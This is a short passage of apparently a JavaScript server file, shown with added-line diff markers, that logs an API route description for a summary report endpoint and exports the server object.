+  1518→console.log('  GET  /api/reports/summary  - Generate summary report');
+  1519→console.log('');
+  1520→
+  1521→export { server };
+  1522→
